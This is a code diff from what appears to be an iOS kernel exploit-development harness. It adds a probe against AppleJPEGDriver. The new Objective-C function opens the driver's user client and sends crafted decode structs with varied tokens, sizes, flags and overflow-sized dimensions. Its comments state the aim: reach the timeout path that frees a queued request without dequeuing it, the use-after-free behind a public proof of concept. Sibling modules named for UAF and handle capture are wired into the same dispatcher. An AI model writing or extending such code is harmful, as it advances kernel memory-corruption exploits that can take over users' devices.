@@ -1866,6 +1866,137 @@ NSString *ModJPEGUAF(void) {
     return out;
 }
 
+// ---- find the SYNC decode that times out -----------------------------------
+// The UAF run completed without a panic: 500 victim async requests, 900
+// reclaim requests, driver healthy 4/4, wired delta 0.  So the stale queue was
+// never walked.  The reason is that the public PoC's panic is DEFERRED to
+// Camera, which performs a SYNC decode that waits 10s and then times out - and
+// it is the timeout path that calls pool_free() without dequeuing (req+0x78).
+// Our sync decode returns 0xe00002c2 (bad argument) while the same struct with
+// asyncToken != 0 returns kr=0, so the sync path validates something the async
+// path does not.  This isolates that variable: same struct, asyncToken 0 vs
+// non-zero, then one field at a time.
+NSString *ModJPEGSyncProbe(void) {
+    NSMutableString *out = [NSMutableString string];
+    io_connect_t c = 0;
+    int r = openUserClient("AppleJPEGDriver", 0, &c);
+    if (r != 0) { [out appendFormat:@"AppleJPEGDriver: not openable (kr=%#x)\n", r]; return out; }
+
+    const uint32_t W = 64, H = 64;
+    UIGraphicsBeginImageContext(CGSizeMake(W, H));
+    [[UIColor redColor] setFill];
+    UIRectFill(CGRectMake(0, 0, W, H));
+    UIImage *im = UIGraphicsGetImageFromCurrentImageContext();
+    UIGraphicsEndImageContext();
+    NSData *jpeg = UIImageJPEGRepresentation(im, 0.9);
+    if (!jpeg) { [out appendString:@"JPEG generation failed\n"]; IOServiceClose(c); return out; }
+    IOSurfaceRef src = jpegMakeSrc(jpeg);
+    IOSurfaceRef dst = jpegMakeDst(W, H);
+    if (!src || !dst) {
+        [out appendFormat:@"surface creation failed\n"];
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        IOServiceClose(c);
+        return out;
+    }
+    uint32_t srcID = IOSurfaceGetID(src), dstID = IOSurfaceGetID(dst);
+    [out appendFormat:@"src=%u dst=%u jpeg=%lu B\n", srcID, dstID,
+        (unsigned long)jpeg.length];
+
+    // helper: one call with a caller-chosen struct, timed
+    void (^call)(const char *, JPEGIOStruct) = ^(const char *label, JPEGIOStruct in) {
+        JPEGIOStruct o; size_t os = sizeof o;
+        uint64_t t0 = clock_gettime_nsec_np(CLOCK_MONOTONIC);
+        kern_return_t kr = IOConnectCallStructMethod(c, 1, &in, sizeof in, &o, &os);
+        uint64_t dt = clock_gettime_nsec_np(CLOCK_MONOTONIC) - t0;
+        [out appendFormat:@"%-46s kr=%#x out=%zu B %llu ms\n",
+            label, kr, os, (unsigned long long)(dt / 1000000ULL)];
+    };
+
+    // 1. the variable that matters: asyncToken
+    JPEGIOStruct base;
+    memset(&base, 0, sizeof base);
+    base.sourceID = srcID; base.destID = dstID;
+    base.width = W; base.height = H; base.outWidth = W; base.outHeight = H;
+    base.subsampling = 3; base.asyncToken = 0x4141;
+    call("token=0x4141 (known kr=0)", base);
+    base.asyncToken = 0;
+    call("token=0, inSize=0", base);
+
+    // 2. inSize variants on the sync path
+    base.inSize = (uint32_t)jpeg.length;
+    call("token=0, inSize=jpeg.length", base);
+    base.inSize = W * H;
+    call("token=0, inSize=W*H", base);
+    base.inSize = W * H * 4;
+    call("token=0, inSize=W*H*4", base);
+    base.inSize = 7;
+    call("token=0, inSize=7", base);
+    base.inSize = 0;
+
+    // 3. outSize variants
+    base.outSize = W * H * 4;
+    call("token=0, outSize=W*H*4", base);
+    base.outSize = 7;
+    call("token=0, outSize=7", base);
+    base.outSize = 0;
+    call("token=0, outSize=0", base);
+    base.outSize = W * H * 4;
+
+    // 4. subsampling
+    const uint32_t subs[] = {0, 1, 2, 3, 4, 5};
+    for (int i = 0; i < 6; i++) {
+        base.subsampling = subs[i];
+        call([[NSString stringWithFormat:@"token=0, subsampling=%u", subs[i]]
+              UTF8String], base);
+    }
+    base.subsampling = 3;
+
+    // 5. flags (bit0 = progressive)
+    for (int f = 1; f <= 4; f <<= 1) {
+        base.flags = (uint8_t)f;
+        call([[NSString stringWithFormat:@"token=0, flags=%d", f] UTF8String], base);
+    }
+    base.flags = 0;
+
+    // 6. codecID
+    for (int k = 0; k < 4; k++) {
+        base.codecID = (uint32_t)k;
+        call([[NSString stringWithFormat:@"token=0, codecID=%d", k] UTF8String], base);
+    }
+    base.codecID = 0;
+
+    // 7. outWidth/outHeight zeroed (the fast-path check)
+    base.outWidth = 0; base.outHeight = 0;
+    call("token=0, outW/H=0", base);
+    base.outWidth = W; base.outHeight = H;
+
+    // 8. xy offsets
+    base.xOffset = 0; base.yOffset = 0;
+    call("token=0, xyOffset=0", base);
+
+    // 9. widths/heights that cannot complete - a decode that can never finish
+    //    is exactly what makes the 10s timeout path fire
+    base.width = 1; base.height = 1;
+    base.outWidth = 1; base.outHeight = 1;
+    call("token=0, 1x1", base);
+    base.width = 0xffff; base.height = 0xffff;
+    base.outWidth = 0xffff; base.outHeight = 0xffff;
+    call("token=0, 65535x65535 (overflow)", base);
+    base.width = 0x7fffffff; base.height = 0x7fffffff;
+    base.outWidth = 0x7fffffff; base.outHeight = 0x7fffffff;
+    call("token=0, 0x7fffffff sq (overflow)", base);
+
+    // 10. and the same with the token set, to see if async ignores these
+    base.asyncToken = 0x4141;
+    call("token=0x4141, 0x7fffffff sq (overflow)", base);
+
+    CFRelease(src); CFRelease(dst);
+    IOServiceClose(c);
+    [out appendString:@"sync probe done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -1915,6 +2046,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"aks handle capture"])  return ModAKSHandleCapture();
     if ([name hasPrefix:@"jpeg abi"])            return ModJPEGABI();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
+    if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
